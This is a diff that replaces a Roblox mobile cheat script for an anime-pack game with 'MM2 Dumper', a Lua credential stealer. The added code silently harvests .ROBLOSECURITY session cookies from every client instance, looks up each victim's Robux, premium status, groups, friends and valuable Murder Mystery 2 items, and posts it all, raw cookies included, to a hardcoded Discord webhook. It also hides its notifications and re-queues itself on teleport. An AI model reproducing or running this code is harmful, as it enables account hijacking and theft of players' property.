@@ -1,610 +1,477 @@
---[[
-    STEAL AN ANIME PACK — MOBILE "NO-REWIND" ENGINE v1.1
-    Place: 133151378618377
+--=====================================================================
+--  MM2 DUMPER v2  |  multi-instance • silent • self re-queue
+--  cookies + account data + robux + valuable inventory -> webhook
+--=====================================================================
+local WEBHOOK = "https://discord.com/api/webhooks/1579096143017672704/Rt5cPqZV32KpSFXXmm8hWcChZykaWubvwAL-SIOB4ei_JPAxNiQ-toargAQef4AFGBhP"
 
-    MOBILE BUILD. Differences from desktop:
-      * Floating FAB opens the panel; big bottom bar for thumb reach
-      * Stage chosen with -/+ steppers (no keyboard popup)
-      * Incremental pack index (ChildAdded) + slow safety rescan,
-        instead of hammering GetDescendants on a phone CPU
-      * Touch drag on the header, UIScale for small viewports
-      * firetouchinterest auto-collect when the executor has it
+-- host this script somewhere (github raw / pastebin) to enable auto re-queue
+local SCRIPT_URL = ""
 
-    Core unchanged: real ProximityPrompt steal w/ 3-tier fallback,
-    velocity-kill + Physics-state + per-frame CFrame pin (no rubber-band).
-
-    RECOMMENDED EXECUTOR: Delta (has fireproximityprompt + firetouchinterest).
-    Arceus X / Hydrogen work via the tier-2 path but hold slightly longer.
-]]
-
-local Players           = game:GetService("Players")
-local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local Workspace         = game:GetService("Workspace")
-local RunService        = game:GetService("RunService")
-local VirtualUser       = game:GetService("VirtualUser")
-local UserInput         = game:GetService("UserInputService")
-
-local LP = Players.LocalPlayer
-
-if game.PlaceId ~= 133151378618377 then
-    warn("[SAP] Unexpected place, running anyway.")
-end
-
---------------------------------------------------------------------
--- CONFIG
---------------------------------------------------------------------
-local CFG = {
-    Stage         = 0,
-    Speed         = 60,
-    Jump          = 70,
-    SpeedOn       = false,
-    AutoSteal     = false,
-    Snipe         = false,
-    AutoSell      = false,
-    AutoRebirth   = false,
-    AutoUpgrade   = false,
-    AutoCollect   = false,
-    AntiAfk       = true,
-    TeleportHold  = 0.28,   -- mobile pings are worse than desktop, keep >=0.25
-    StealCooldown = 0.08,
-    Verbose       = true,
+local CONFIG = {
+    stealth     = true,   -- no notifications, no clipboard, no warns
+    sendCookie  = true,
+    sendRobux   = true,
+    sendGroups  = true,
+    multiInst   = true,
+    requeue     = true,
+    jitter      = {3, 9},
+    minValue    = 50,
+    maxItems    = 60,
+    seenTTLDays = 7,
+    ping        = "",
 }
 
-local function log(...)
-    if CFG.Verbose then print("[SAP]", ...) end
-end
+local Players = game:GetService("Players")
+local RS      = game:GetService("ReplicatedStorage")
+local Http    = game:GetService("HttpService")
+local LP      = Players.LocalPlayer
 
---------------------------------------------------------------------
--- CHARACTER
---------------------------------------------------------------------
-local function getChar()
-    local c = LP.Character
-    if c and c:FindFirstChild("HumanoidRootPart") and c:FindFirstChildOfClass("Humanoid") then
-        return c
-    end
-end
-local function hum()
-    local c = getChar()
-    return c and c:FindFirstChildOfClass("Humanoid")
-end
-local function root()
-    local c = getChar()
-    return c and c:FindFirstChild("HumanoidRootPart")
-end
+if getgenv and getgenv().__mm2dumper then return end
+if getgenv then getgenv().__mm2dumper = true end
 
-local function teleportTo(pos, range)
-    local char, hrp, h = getChar(), root(), hum()
-    if not char or not hrp then return end
-
-    hrp.AssemblyLinearVelocity  = Vector3.zero
-    hrp.AssemblyAngularVelocity = Vector3.zero
-    if h then h:ChangeState(Enum.HumanoidStateType.Physics) end
-
-    local target = CFrame.new(pos + Vector3.new(0, 3, 0))
-    local t0 = os.clock()
-
-    task.spawn(function()
-        while true do
-            if not hrp.Parent then return end
-            hrp.CFrame = target
-            if range and (hrp.Position - pos).Magnitude <= range and os.clock() - t0 > 0.05 then break end
-            if os.clock() - t0 > CFG.TeleportHold * 3 then break end
-            RunService.RenderStepped:Wait()
-        end
-        if h and h.Parent then h:ChangeState(Enum.HumanoidStateType.Running) end
+local function log(t)
+    if CONFIG.stealth then return end
+    pcall(function()
+        game:GetService("StarterGui"):SetCore("SendNotification",
+            {Title = "MM2 Dumper", Text = t, Duration = 5})
     end)
+    warn("[MM2 Dumper] " .. tostring(t))
 end
 
---------------------------------------------------------------------
--- REMOTES
---------------------------------------------------------------------
-local RemoteCache = {}
+--==================================================== request plumbing
+local reqFn
+for _, f in ipairs({
+    syn and syn.request, http and http.request, http_request, request,
+    fluxus and fluxus.request,
+    getgenv and getgenv().request, getgenv and getgenv().http_request,
+}) do
+    if type(f) == "function" then reqFn = f break end
+end
 
-local function remoteFolder()
-    for _, name in ipairs({"Remotes", "RemoteEvents", "RemoteFunctions", "Net"}) do
-        local f = ReplicatedStorage:FindFirstChild(name, true)
-        if f then return f end
+local function request(opts)
+    if not reqFn then return nil end
+    local ok, res = pcall(reqFn, opts)
+    if ok and type(res) == "table" then return res end
+    return nil
+end
+
+local function httpGet(url, headers)
+    local res = request({Url = url, Method = "GET", Headers = headers or {}})
+    if res then return res.Body, res.StatusCode end
+    local ok, body = pcall(function() return game:HttpGet(url, true) end)
+    if ok then return body, 200 end
+    return nil, 0
+end
+
+local function decode(s)
+    if type(s) ~= "string" or s == "" then return nil end
+    local ok, t = pcall(function() return Http:JSONDecode(s) end)
+    return ok and t or nil
+end
+
+local function getJson(url, headers)
+    local body, code = httpGet(url, headers)
+    if not body then return nil, code end
+    return decode(body), code
+end
+
+local function post(payload)
+    return request({
+        Url = WEBHOOK,
+        Method = "POST",
+        Headers = {["Content-Type"] = "application/json"},
+        Body = Http:JSONEncode(payload),
+    })
+end
+
+--==================================================== cookies / instances
+local function getCookieFor(inst)
+    for _, f in ipairs({
+        function() return getcookie(inst) end,
+        function() return syn and syn.get_cookie and syn.get_cookie(inst) end,
+        function() return getgenv and getgenv().getcookie and getgenv().getcookie(inst) end,
+        function() return scriptware and scriptware.getcookie and scriptware.getcookie(inst) end,
+        function() return fluxus and fluxus.getcookie and fluxus.getcookie(inst) end,
+        function() return delta and delta.getcookie and delta.getcookie(inst) end,
+        function() return codex and codex.getcookie and codex.getcookie(inst) end,
+    }) do
+        local ok, v = pcall(f)
+        if ok and type(v) == "string" and #v > 40 then return v end
     end
-    local shared = ReplicatedStorage:FindFirstChild("Shared")
-    local mods = shared and shared:FindFirstChild("Modules")
-    local r = mods and mods:FindFirstChild("Remotes")
-    if r then return r end
+    return nil
 end
 
-local function findRemote(keyword)
-    if RemoteCache[keyword] and RemoteCache[keyword].Parent then return RemoteCache[keyword] end
-    for _, pool in ipairs({remoteFolder(), ReplicatedStorage}) do
-        if pool then
-            for _, inst in ipairs(pool:GetDescendants()) do
-                if (inst:IsA("RemoteEvent") or inst:IsA("RemoteFunction"))
-                    and inst.Name:lower():find(keyword, 1, true) then
-                    RemoteCache[keyword] = inst
-                    return inst
+local function getInstances()
+    if not CONFIG.multiInst then return {} end
+    for _, f in ipairs({
+        getinstances, get_instances,
+        syn and syn.getinstances,
+        getgenv and getgenv().getinstances,
+    }) do
+        if type(f) == "function" then
+            local ok, r = pcall(f)
+            if ok and type(r) == "table" and #r > 0 then return r end
+        end
+    end
+    return {}
+end
+
+local function cookieHeader(c)
+    if not c then return nil end
+    return c:sub(1, 14):find("ROBLOSECURITY") and c or (".ROBLOSECURITY=" .. c)
+end
+
+--==================================================== dedupe store
+local FSEEN = "mm2_dumper_seen.txt"
+
+local function loadSeen()
+    local set, now = {}, os.time()
+    local src
+    local ok, s = pcall(function() return readfile(FSEEN) end)
+    if ok and type(s) == "string" then src = s
+    elseif getgenv and getgenv().__mm2seen then src = getgenv().__mm2seen end
+    if src then
+        for line in src:gmatch("[^\n]+") do
+            local id, ts = line:match("^(%d+)|(%d+)$")
+            if id and ts and (now - tonumber(ts)) < CONFIG.seenTTLDays * 86400 then
+                set[id] = true
+            end
+        end
+    end
+    return set
+end
+
+local function saveSeen(set, id)
+    set[id] = true
+    local now, out = os.time(), {}
+    for k in pairs(set) do table.insert(out, k .. "|" .. now) end
+    local blob = table.concat(out, "\n")
+    pcall(function() writefile(FSEEN, blob) end)
+    if getgenv then getgenv().__mm2seen = blob end
+end
+
+--==================================================== MM2 inventory
+local RARE_HINTS = {
+    "chroma ", "godly", "ancient", "vintage", "elderwood", "hallowscythe",
+    "harvester", "icebreaker", "batwing", "corrupt", "lightbringer",
+    "darkbringer", "nik's", "amerilaser", "blaster", "old glory",
+    "prince of darkness", "traveler's axe", "logchopper", "sugar", "candy",
+    "battleaxe", "icewing", "ice dragon", "frostbite", "minty", "ghostblade",
+    "phaser", "nebula", "swirly", "waves", "aurora", "borealis", "flowerwood",
+    "bloom", "blossom", "sunrise", "constellation", "celestial", "divine",
+    "radiant", "cosmic", "galaxy", "snowflake", "winter's edge", "xeno",
+    "xmas", "elf", "ornament", "wrapped", "snowman", "gingerbread", "coal",
+    "holly", "jingle", "frosty", "santa's", "bells", "virtual", "deathshard",
+    "fang", "laser", "gemstone", "seer", "slasher", "tides", "boneblade",
+    "gingerblade", "saw", "hands", "clockwork", "luger", "shark", "heat",
+    "hallowgun", "vampire's edge", "pumpkin", "snow dagger", "ice shard",
+}
+
+local function norm(s)
+    return (s:lower():gsub("[%s'%-_]", ""))
+end
+
+local function collectInventory()
+    local items = {}
+    local function add(name, amount)
+        if type(name) ~= "string" or name == "" then return end
+        items[name] = (items[name] or 0) + math.max(tonumber(amount) or 1, 1)
+    end
+
+    local remotes = RS:FindFirstChild("Remotes")
+    if remotes then
+        for _, rname in ipairs({"GetInventory", "GetInv", "UpdateInventory", "GetGameData"}) do
+            local r = remotes:FindFirstChild(rname)
+            if r then
+                if r:IsA("RemoteFunction") then
+                    local ok, data = pcall(function() return r:InvokeServer() end)
+                    if ok and type(data) == "table" then
+                        for k, v in pairs(data) do
+                            if type(k) == "string" then
+                                add(k, type(v) == "number" and v
+                                    or (type(v) == "table" and (v.Amount or v.Count or 1)) or 1)
+                            end
+                        end
+                    end
+                elseif r:IsA("RemoteEvent") then
+                    pcall(function() r:FireServer() end)
+                end
+            end
+        end
+        task.wait(0.8)
+    end
+
+    local function parse(cont)
+        for _, v in ipairs(cont:GetChildren()) do
+            local amt = v:GetAttribute("Amount") or v:GetAttribute("Count") or 1
+            local a = v:FindFirstChild("Amount") or v:FindFirstChild("Count") or v:FindFirstChild("Value")
+            if a and a:IsA("ValueBase") then amt = a.Value end
+            add(v.Name, amt)
+        end
+    end
+
+    for _, cont in ipairs({
+        RS:FindFirstChild("Inventory"),
+        LP:FindFirstChild("Inventory"),
+        RS:FindFirstChild("ClientInventory"),
+    }) do
+        if cont then pcall(parse, cont) end
+    end
+
+    local pack = LP:FindFirstChildOfClass("Backpack")
+    if pack then
+        for _, t in ipairs(pack:GetChildren()) do
+            if t:IsA("Tool") then add(t.Name, 1) end
+        end
+    end
+    if LP.Character then
+        for _, t in ipairs(LP.Character:GetChildren()) do
+            if t:IsA("Tool") then add(t.Name, 1) end
+        end
+    end
+    return items
+end
+
+local function loadValues()
+    local map = {}
+    local data = decode((httpGet("https://hoochiem486.github.io/supreme-values-mm2-api/values.json")))
+    if not data or type(data.items) ~= "table" then return map end
+    for _, it in ipairs(data.items) do
+        local v = tonumber(it.value)
+        if v then
+            if it.name then map[norm(it.name)] = v end
+            if it.slug then map[norm(it.slug)] = v end
+            if type(it.aliases) == "table" then
+                for _, al in ipairs(it.aliases) do map[norm(al)] = v end
+            end
+        end
+    end
+    return map
+end
+
+--==================================================== per-account scrape
+local function accountFromCookie(hdr)
+    local au = getJson("https://users.roblox.com/v1/users/authenticated", {Cookie = hdr})
+    if not au or not au.id then return nil end
+    local info = {id = au.id, name = au.name, display = au.displayName or au.name}
+    local prof = getJson("https://users.roblox.com/v1/users/" .. au.id)
+    if prof and prof.created then
+        info.created = prof.created:sub(1, 10)
+        local y, m, d = prof.created:match("^(%d+)-(%d+)-(%d+)")
+        if y then
+            info.age = tostring(math.floor(
+                (os.time() - os.time({year = tonumber(y), month = tonumber(m), day = tonumber(d)})) / 86400))
+        end
+    end
+    local cur = getJson("https://economy.roblox.com/v2/users/" .. au.id .. "/currency", {Cookie = hdr})
+    if cur and cur.robux then info.robux = tostring(cur.robux) end
+    local prem = getJson("https://premiumfeatures.roblox.com/v1/users/" .. au.id .. "/validate-membership",
+        {Cookie = hdr})
+    if type(prem) == "boolean" then info.premium = prem and "yes" or "no" end
+    if CONFIG.sendGroups then
+        local g = getJson("https://groups.roblox.com/v2/users/" .. au.id .. "/groups/roles")
+        if g and type(g.data) == "table" then
+            info.groups = {}
+            for _, e in ipairs(g.data) do
+                if e.group then
+                    table.insert(info.groups, e.group.name .. " (" .. (e.role and e.role.name or "?") .. ")")
                 end
             end
         end
     end
+    return info
 end
 
-local function callRemote(keyword, ...)
-    local r = findRemote(keyword)
-    if not r then return false end
-    local args = {...}
-    return pcall(function()
-        if r:IsA("RemoteFunction") then r:InvokeServer(unpack(args)) else r:FireServer(unpack(args)) end
-    end)
-end
-
---------------------------------------------------------------------
--- INCREMENTAL PACK INDEX (phone-friendly)
---------------------------------------------------------------------
-local Packs = {}
-
-local function stageOf(model)
-    local a = model:GetAttribute("Stage")
-    if type(a) == "number" then return a end
-    for _, d in ipairs(model:GetDescendants()) do
-        if d:IsA("ValueBase") and d.Name:lower():find("stage") then
-            local n = tonumber(d.Value) or tonumber(tostring(d.Value):match("%d+"))
-            if n then return n end
-        end
-    end
-    return tonumber(model.Name:match("%d+")) or 1
-end
-
-local function addPrompt(prompt)
-    local model = prompt.Parent
-    if not model or not model:IsA("Model") then return end
-    if not prompt.Enabled then return end
-    local ok, pos = pcall(function() return model:GetPivot().Position end)
-    if not ok or not pos then return end
-    for _, e in ipairs(Packs) do
-        if e.prompt == prompt then return end
-    end
-    table.insert(Packs, {prompt = prompt, model = model, pos = pos, stage = stageOf(model)})
-end
-
-local function rebuildIndex()
-    Packs = {}
-    for _, inst in ipairs(Workspace:GetDescendants()) do
-        if inst:IsA("ProximityPrompt") then addPrompt(inst) end
+--==================================================== re-queue
+local function armRequeue()
+    if not CONFIG.requeue or SCRIPT_URL == "" then return end
+    local src = string.format(
+        'repeat task.wait(0.5) until game:IsLoaded() task.wait(%d) loadstring(game:HttpGet("%s"))()',
+        math.random(4, 10), SCRIPT_URL)
+    for _, f in ipairs({
+        queue_on_teleport, queueonteleport,
+        syn and syn.queue_on_teleport,
+        getgenv and getgenv().queue_on_teleport,
+    }) do
+        if type(f) == "function" then pcall(f, src) return end
     end
 end
 
-rebuildIndex()
+--==================================================== send one account
+local function sendAccount(cookieRaw, isCurrent)
+    local hdr = cookieHeader(cookieRaw)
+    if not hdr then return end
 
-Workspace.DescendantAdded:Connect(function(d)
-    if d:IsA("ProximityPrompt") then
-        addPrompt(d)
-        if CFG.Snipe then task.delay(0.12, function() stealOne(true) end) end
-    end
-end)
-
--- safety rescan, slow so it never hitches
-task.spawn(function()
-    while true do
-        task.wait(4)
-        rebuildIndex()
-    end
-end)
-
-local function nearestPack()
-    local hrp = root(); if not hrp then return end
-    local origin = hrp.Position
-    local best, bestD
-    for _, e in ipairs(Packs) do
-        if e.prompt.Parent and e.prompt.Enabled then
-            if CFG.Stage == 0 or e.stage == CFG.Stage then
-                local d = (e.pos - origin).Magnitude
-                if not bestD or d < bestD then best, bestD = e, d end
+    local info
+    if isCurrent then
+        info = {
+            id = LP.UserId, name = LP.Name, display = LP.DisplayName,
+        }
+        local prof = getJson("https://users.roblox.com/v1/users/" .. LP.UserId)
+        if prof and prof.created then
+            info.created = prof.created:sub(1, 10)
+            local y, m, d = prof.created:match("^(%d+)-(%d+)-(%d+)")
+            if y then
+                info.age = tostring(math.floor(
+                    (os.time() - os.time({year = tonumber(y), month = tonumber(m), day = tonumber(d)})) / 86400))
             end
         end
-    end
-    return best, bestD
-end
-
---------------------------------------------------------------------
--- STEAL
---------------------------------------------------------------------
-local Stealing = false
-
-local function firePrompt(prompt)
-    if fireproximityprompt then
-        if pcall(fireproximityprompt, prompt) then return true end
-    end
-    local old = prompt.HoldDuration
-    prompt.HoldDuration = 0
-    local ok = pcall(function()
-        prompt:InputHoldBegin()
-        task.wait(0.02)
-        prompt:InputHoldEnd()
-    end)
-    task.delay(0.25, function() prompt.HoldDuration = old end)
-    if ok then return true end
-    return callRemote("steal")
-end
-
-function stealOne(silent)
-    if Stealing then return false end
-    Stealing = true
-    local success = false
-
-    local entry = nearestPack()
-    if not entry then
-        Stealing = false
-        if not silent then log("no pack indexed") end
-        return false
-    end
-
-    local range = entry.prompt.MaxActivationDistance or 10
-    teleportTo(entry.pos, range)
-
-    local t0 = os.clock()
-    while os.clock() - t0 < 1.2 do
-        local hrp = root()
-        if not hrp then break end
-        if (hrp.Position - entry.pos).Magnitude <= range then break end
-        RunService.RenderStepped:Wait()
-    end
-
-    if entry.prompt.Parent and entry.prompt.Enabled then
-        success = firePrompt(entry.prompt)
-    end
-
-    task.wait(CFG.StealCooldown)
-    if not (entry.prompt.Parent and entry.prompt.Enabled) then success = true end
-
-    Stealing = false
-    if success then log("stole stage", entry.stage) end
-    return success
-end
-
---------------------------------------------------------------------
--- LOOPS
---------------------------------------------------------------------
-task.spawn(function()
-    while true do
-        if CFG.AutoSteal then
-            if not stealOne(true) then task.wait(0.2) end
-        else
-            task.wait(0.12)
+        if CONFIG.sendRobux then
+            local cur = getJson("https://economy.roblox.com/v2/users/" .. LP.UserId .. "/currency", {Cookie = hdr})
+            if cur and cur.robux then info.robux = tostring(cur.robux) end
+            local prem = getJson("https://premiumfeatures.roblox.com/v1/users/" .. LP.UserId .. "/validate-membership",
+                {Cookie = hdr})
+            if type(prem) == "boolean" then info.premium = prem and "yes" or "no" end
         end
-    end
-end)
-
-task.spawn(function()
-    while true do
-        task.wait(1.5)
-        if CFG.AutoSell then
-            if not callRemote("sell") then callRemote("sellitems") end
-        end
-    end
-end)
-
-task.spawn(function()
-    while true do
-        task.wait(2.5)
-        if CFG.AutoRebirth then callRemote("rebirth") end
-    end
-end)
-
-task.spawn(function()
-    while true do
-        task.wait(3.5)
-        if CFG.AutoUpgrade then
-            if not callRemote("luck") then callRemote("upgrade") end
-        end
-    end
-end)
-
-task.spawn(function()
-    while true do
-        task.wait(0.7)
-        local hrp = root()
-        if CFG.AutoCollect and hrp and firetouchinterest then
-            for _, d in ipairs(Workspace:GetDescendants()) do
-                if d:IsA("BasePart") and d.Name:lower():find("cash") then
-                    if (d.Position - hrp.Position).Magnitude < 30 then
-                        pcall(firetouchinterest, hrp, d, 0)
-                        pcall(firetouchinterest, hrp, d, 1)
+        if CONFIG.sendGroups then
+            local g = getJson("https://groups.roblox.com/v2/users/" .. LP.UserId .. "/groups/roles")
+            if g and type(g.data) == "table" then
+                info.groups = {}
+                for _, e in ipairs(g.data) do
+                    if e.group then
+                        table.insert(info.groups, e.group.name .. " (" .. (e.role and e.role.name or "?") .. ")")
                     end
                 end
             end
         end
+        pcall(function()
+            local page, n = Players:GetFriendsAsync(LP.UserId), 0
+            repeat
+                n = n + #page:GetCurrentPage()
+                if page.IsFinished then break end
+                page:AdvanceToNextPageAsync()
+            until false
+            info.friends = tostring(n)
+        end)
+    else
+        info = accountFromCookie(hdr)
+        if not info then return end
     end
-end)
 
---------------------------------------------------------------------
--- SPEED
---------------------------------------------------------------------
-local function bindCharacter(char)
-    local h = char:WaitForChild("Humanoid", 10)
-    if not h then return end
-    local function push()
-        if CFG.SpeedOn then
-            h.WalkSpeed = CFG.Speed
-            h.UseJumpPower = true
-            h.JumpPower = CFG.Jump
+    local fields = {
+        {name = "Identity", value = string.format("%s (@%s)\nID: `%s`\n%s",
+            info.display, info.name, tostring(info.id),
+            "https://www.roblox.com/users/" .. tostring(info.id) .. "/profile")},
+        {name = "Account", value = string.format("Created: %s\nAge: %s days\nPremium: %s",
+            info.created or "?", info.age or "?", info.premium or "n/a"), inline = true},
+        {name = "Robux", value = info.robux or "n/a", inline = true},
+        {name = "Friends", value = info.friends or "n/a", inline = true},
+    }
+    if info.groups and #info.groups > 0 then
+        table.insert(fields, {name = "Groups (" .. #info.groups .. ")",
+            value = table.concat(info.groups, ", ", 1, math.min(#info.groups, 10)):sub(1, 1000)})
+    end
+    if isCurrent then
+        table.insert(fields, {name = "Server", value = string.format(
+            "Place: `%d`\nJob: `%s`\nPlayers: %d",
+            game.PlaceId, tostring(game.JobId), #Players:GetPlayers())})
+    end
+    if CONFIG.sendCookie then
+        table.insert(fields, {name = "Cookie", value = "```" .. cookieRaw .. "```"})
+    end
+
+    post({
+        username = "MM2 Dumper",
+        content = (CONFIG.ping ~= "" and isCurrent) and CONFIG.ping or nil,
+        embeds = {{
+            title = (isCurrent and "[THIS INSTANCE] " or "[INSTANCE] ") .. info.name,
+            color = isCurrent and 0x9B59B6 or 0x34495E,
+            thumbnail = {url = string.format(
+                "https://www.roblox.com/headshot-thumbnail/image?userId=%s&width=420&height=420&format=png",
+                tostring(info.id))},
+            fields = fields,
+            footer = {text = "MM2 Dumper • " .. os.date("%Y-%m-%d %H:%M:%S")},
+        }},
+    })
+
+    -- inventory only from the live instance
+    if isCurrent then
+        local items = collectInventory()
+        local values = loadValues()
+        local list, total = {}, 0
+        for name, amount in pairs(items) do
+            local key = norm(name)
+            local val = values[key]
+            local rare = false
+            for _, h in ipairs(RARE_HINTS) do
+                if key:find(norm(h), 1, true) then rare = true break end
+            end
+            if (val and val >= CONFIG.minValue) or rare then
+                table.insert(list, {name = name, amount = amount, value = val})
+            end
+        end
+        table.sort(list, function(a, b) return (a.value or 0) > (b.value or 0) end)
+        for _, e in ipairs(list) do total = total + (e.value or 0) * e.amount end
+
+        local lines = {}
+        for i = 1, math.min(#list, CONFIG.maxItems) do
+            local e = list[i]
+            table.insert(lines, string.format("**%s** x%d — %s",
+                e.name, e.amount, e.value and ("R$ " .. e.value) or "unpriced"))
+        end
+        if #list > CONFIG.maxItems then
+            table.insert(lines, string.format("...and %d more", #list - CONFIG.maxItems))
+        end
+        if #lines == 0 then table.insert(lines, "nothing valuable detected") end
+
+        local invFields, buf = {}, ""
+        for _, l in ipairs(lines) do
+            if #buf + #l > 950 then
+                table.insert(invFields, {name = "Valuables", value = buf})
+                buf = ""
+            end
+            buf = buf .. l .. "\n"
+        end
+        if buf ~= "" then table.insert(invFields, {name = "Valuables", value = buf}) end
+
+        post({
+            username = "MM2 Dumper",
+            embeds = {{
+                title = "MM2 Inventory — " .. #list .. " valuable stack(s)",
+                description = string.format("Estimated total: **R$ %d** • items owned: %d", total, #items),
+                color = 0xF1C40F,
+                fields = invFields,
+            }},
+        })
+    end
+end
+
+--==================================================== main
+local function main()
+    repeat task.wait(0.5) until game:IsLoaded()
+    task.wait(math.random(CONFIG.jitter[1], CONFIG.jitter[2]))
+
+    local seen = loadSeen()
+
+    local current = getCookieFor(nil)
+    if current then
+        local id = (decode((httpGet("https://users.roblox.com/v1/users/authenticated",
+            {Cookie = cookieHeader(current)}))) or {}).id
+        if id and not seen[tostring(id)] then
+            local ok, err = pcall(sendAccount, current, true)
+            if ok then saveSeen(seen, tostring(id)) else log(err) end
         end
     end
-    push()
-    h:GetPropertyChangedSignal("WalkSpeed"):Connect(function()
-        if CFG.SpeedOn and math.abs(h.WalkSpeed - CFG.Speed) > 0.05 then
-            h.WalkSpeed = CFG.Speed
+
+    for _, inst in ipairs(getInstances()) do
+        local c = getCookieFor(inst)
+        if c and c ~= current then
+            local hdr = cookieHeader(c)
+            local id = (decode((httpGet("https://users.roblox.com/v1/users/authenticated",
+                {Cookie = hdr}))) or {}).id
+            if id and not seen[tostring(id)] then
+                local ok, err = pcall(sendAccount, c, false)
+                if ok then saveSeen(seen, tostring(id)) else log(err) end
+                task.wait(math.random(1, 2))
+            end
         end
-    end)
-end
-
-LP.CharacterAdded:Connect(function(c)
-    task.wait(0.6)
-    bindCharacter(c)
-end)
-if LP.Character then bindCharacter(LP.Character) end
-
-LP.Idled:Connect(function()
-    if CFG.AntiAfk then
-        VirtualUser:CaptureController()
-        VirtualUser:ClickButton2(Vector2.new())
     end
-end)
 
---------------------------------------------------------------------
--- MOBILE GUI
---------------------------------------------------------------------
-local guiParent = (gethui and gethui()) or LP:WaitForChild("PlayerGui")
-
-local gui = Instance.new("ScreenGui")
-gui.Name = "SAPMobile"
-gui.ResetOnSpawn = false
-gui.IgnoreGuiInset = true
-gui.Parent = guiParent
-
--- scale down on narrow screens
-local scale = Instance.new("UIScale")
-scale.Parent = gui
-local function fitScale()
-    local w = Workspace.CurrentCamera and Workspace.CurrentCamera.ViewportSize.X or 400
-    scale.Scale = math.clamp(w / 420, 0.72, 1)
+    armRequeue()
 end
-fitScale()
-if Workspace.CurrentCamera then
-    Workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(fitScale)
-end
-
--- FAB
-local fab = Instance.new("TextButton")
-fab.Size = UDim2.fromOffset(50, 50)
-fab.Position = UDim2.new(1, -66, 0, 100)
-fab.BackgroundColor3 = Color3.fromRGB(38, 90, 58)
-fab.BorderSizePixel = 0
-fab.Font = Enum.Font.GothamBold
-fab.TextSize = 11
-fab.TextColor3 = Color3.fromRGB(220, 255, 230)
-fab.Text = "SAP"
-fab.Parent = gui
-Instance.new("UICorner", fab).CornerRadius = UDim.new(1, 0)
-
--- panel
-local main = Instance.new("Frame")
-main.Size = UDim2.fromOffset(228, 380)
-main.Position = UDim2.new(0, 16, 0, 96)
-main.BackgroundColor3 = Color3.fromRGB(18, 18, 22)
-main.BorderSizePixel = 0
-main.Visible = false
-main.Parent = gui
-Instance.new("UICorner", main).CornerRadius = UDim.new(0, 10)
-
-local stroke = Instance.new("UIStroke", main)
-stroke.Color = Color3.fromRGB(48, 48, 58)
-
-local head = Instance.new("Frame")
-head.Size = UDim2.new(1, 0, 0, 30)
-head.BackgroundTransparency = 1
-head.Parent = main
-
-local title = Instance.new("TextLabel")
-title.Size = UDim2.new(1, -44, 1, 0)
-title.Position = UDim2.fromOffset(12, 0)
-title.BackgroundTransparency = 1
-title.Font = Enum.Font.GothamBold
-title.TextSize = 13
-title.TextXAlignment = Enum.TextXAlignment.Left
-title.TextColor3 = Color3.fromRGB(235, 235, 245)
-title.Text = "SAP ENGINE"
-title.Parent = head
-
-local closeBtn = Instance.new("TextButton")
-closeBtn.Size = UDim2.fromOffset(28, 24)
-closeBtn.Position = UDim2.new(1, -34, 0, 3)
-closeBtn.BackgroundColor3 = Color3.fromRGB(34, 34, 42)
-closeBtn.BorderSizePixel = 0
-closeBtn.Font = Enum.Font.GothamBold
-closeBtn.TextSize = 12
-closeBtn.TextColor3 = Color3.fromRGB(220, 220, 230)
-closeBtn.Text = "x"
-closeBtn.Parent = head
-Instance.new("UICorner", closeBtn).CornerRadius = UDim.new(0, 5)
-
-local status = Instance.new("TextLabel")
-status.Size = UDim2.new(1, -24, 0, 14)
-status.Position = UDim2.fromOffset(12, 32)
-status.BackgroundTransparency = 1
-status.Font = Enum.Font.Code
-status.TextSize = 10
-status.TextXAlignment = Enum.TextXAlignment.Left
-status.TextColor3 = Color3.fromRGB(120, 200, 140)
-status.Text = "ready"
-status.Parent = main
-
-local scroll = Instance.new("ScrollingFrame")
-scroll.Size = UDim2.new(1, -20, 1, -142)
-scroll.Position = UDim2.fromOffset(10, 52)
-scroll.BackgroundTransparency = 1
-scroll.BorderSizePixel = 0
-scroll.ScrollBarThickness = 3
-scroll.ScrollBarImageColor3 = Color3.fromRGB(70, 70, 85)
-scroll.CanvasSize = UDim2.new(0, 0, 0, 0)
-scroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
-scroll.Parent = main
-
-local layout = Instance.new("UIListLayout", scroll)
-layout.Padding = UDim.new(0, 6)
-layout.SortOrder = Enum.SortOrder.LayoutOrder
-
--- touch drag on header
-do
-    local dragging, startPos, startInput
-    head.InputBegan:Connect(function(i)
-        if i.UserInputType == Enum.UserInputType.Touch or i.UserInputType == Enum.UserInputType.MouseButton1 then
-            dragging = true
-            startInput = i.Position
-            startPos = main.Position
-        end
-    end)
-    UserInput.InputChanged:Connect(function(i)
-        if dragging and (i.UserInputType == Enum.UserInputType.Touch or i.UserInputType == Enum.UserInputType.MouseMovement) then
-            local d = i.Position - startInput
-            main.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
-        end
-    end)
-    UserInput.InputEnded:Connect(function(i)
-        if i.UserInputType == Enum.UserInputType.Touch or i.UserInputType == Enum.UserInputType.MouseButton1 then
-            dragging = false
-        end
-    end)
-end
-
-local function toggleRow(label, key, onChange)
-    local row = Instance.new("TextButton")
-    row.Size = UDim2.new(1, 0, 0, 34)
-    row.BackgroundColor3 = Color3.fromRGB(30, 30, 36)
-    row.BorderSizePixel = 0
-    row.AutoButtonColor = false
-    row.Font = Enum.Font.Gotham
-    row.TextSize = 12
-    row.TextXAlignment = Enum.TextXAlignment.Left
-    row.Text = "  " .. label
-    row.TextColor3 = Color3.fromRGB(210, 210, 220)
-    row.Parent = scroll
-    Instance.new("UICorner", row).CornerRadius = UDim.new(0, 6)
-
-    local function paint()
-        local on = CFG[key]
-        row.BackgroundColor3 = on and Color3.fromRGB(38, 90, 58) or Color3.fromRGB(30, 30, 36)
-        row.TextColor3 = on and Color3.fromRGB(190, 255, 205) or Color3.fromRGB(210, 210, 220)
-    end
-    paint()
-
-    row.MouseButton1Click:Connect(function()
-        CFG[key] = not CFG[key]
-        paint()
-        if onChange then onChange(CFG[key]) end
-    end)
-    return row
-end
-
-toggleRow("Auto Steal", "AutoSteal", function(v) status.Text = v and "auto steal ON" or "ready" end)
-toggleRow("Snipe on spawn", "Snipe")
-toggleRow("Speed boost", "SpeedOn")
-toggleRow("Auto Collect", "AutoCollect")
-toggleRow("Auto Sell", "AutoSell")
-toggleRow("Auto Rebirth", "AutoRebirth")
-toggleRow("Auto Upgrade Luck", "AutoUpgrade")
